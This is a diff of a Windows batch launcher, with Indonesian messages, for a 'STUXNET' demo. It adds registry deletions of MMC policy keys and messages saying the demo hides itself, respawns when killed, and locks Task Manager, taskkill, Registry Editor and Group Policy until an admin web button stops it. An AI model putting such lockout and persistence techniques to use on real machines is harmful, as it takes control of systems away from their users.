@@ -76,6 +76,8 @@ reg delete "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Executi
 reg delete "HKLM\SOFTWARE\WOW6432Node\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\regedit.exe" /v Debugger /f >nul 2>&1
 reg delete "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\taskmgr.exe" /v Debugger /f >nul 2>&1
 reg delete "HKLM\SOFTWARE\WOW6432Node\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\taskmgr.exe" /v Debugger /f >nul 2>&1
+reg delete "HKLM\SOFTWARE\Policies\Microsoft\MMC\{8FC0B734-A0E1-11D1-A7D3-0000F87571E3}" /v Restrict_Run /f >nul 2>&1
+reg delete "HKCU\Software\Policies\Microsoft\MMC\{8FC0B734-A0E1-11D1-A7D3-0000F87571E3}" /v Restrict_Run /f >nul 2>&1
 reg add "HKLM\SYSTEM\CurrentControlSet\Control\RadioManagement\SystemRadioState" /ve /t REG_DWORD /d 0 /f >nul 2>&1
 sc start WlanSvc >nul 2>&1
 
@@ -110,11 +112,17 @@ if not exist "%DEMO_DIR%STUXNET.exe" (
 echo [i] STUXNET.exe = launcher + WATCHDOG hidden (satu aplikasi, sama seperti EXE).
 echo [i] Inti STUXNET_CORE.exe jalan tanpa console; viewer kokpit terminal terpisah.
 echo [i] Kalau STUXNET_CORE di-End Task / terminal ditutup -^> otomatis hidup lagi.
-echo [i] Task Manager, taskkill ^& Registry Editor dikunci; proses yang dibunuh otomatis hidup lagi.
+echo [i] Task Manager, taskkill, Registry Editor ^& Group Policy dikunci; proses yang dibunuh otomatis hidup lagi.
 echo [i] Berhenti hanya lewat tombol Closed Connection di web (admin).
 echo.
 
 start "" "%DEMO_DIR%STUXNET.exe"
 
 timeout /t 3 /nobreak >nul
+echo.
+echo [i] Demo jalan di background. Terminal ini tetap terbuka sebagai shell.
+echo [i] Tutup jendela viewer = kembali ke prompt shell, demo tetap hidup.
+echo [i] Ketik exit untuk menutup terminal ini (demo TIDAK ikut berhenti).
+echo.
+cmd /k
 exit /b 0
